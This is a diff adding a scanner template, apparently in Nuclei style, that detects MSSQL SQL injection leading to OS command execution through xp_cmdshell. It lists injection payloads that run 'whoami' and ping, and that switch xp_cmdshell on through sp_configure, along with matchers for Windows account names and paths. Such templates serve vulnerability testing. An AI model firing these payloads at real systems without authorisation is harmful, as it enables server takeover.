@@ -1,0 +1,40 @@
+id: sqli-mssql-xp-cmdshell
+
+info:
+  name: 'MSSQL SQL Injection — xp_cmdshell RCE Detection'
+  severity: 'critical'
+  description: |
+    MSSQL xp_cmdshell 확장 프로시저를 통한 OS 명령 실행(RCE) 탐지.
+    SA 계정·sysadmin 권한 시 서버 완전 장악 가능.
+    ping 명령 시간 지연으로 xp_cmdshell 실행 여부 확인.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "1; EXEC master..xp_cmdshell 'whoami'--"
+  - "1; EXEC xp_cmdshell 'whoami'--"
+  - "'; EXEC master..xp_cmdshell 'whoami'--"
+  - "1; EXEC master..xp_cmdshell 'ping -n 5 127.0.0.1'--"
+  - "'; EXEC sp_configure 'show advanced options',1--"
+  - "'; EXEC sp_configure 'xp_cmdshell',1--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'nt authority\system'
+      - 'nt service\'
+      - 'administrator'
+      - 'xp_cmdshell'
+      - 'windows'
+
+  - type: regex
+    regex:
+      - 'nt authority\\\\(system|network service)'
+      - '[a-z]:\\\\.*>'          # Windows 경로 출력
+
+  - type: time
+    delay: 5
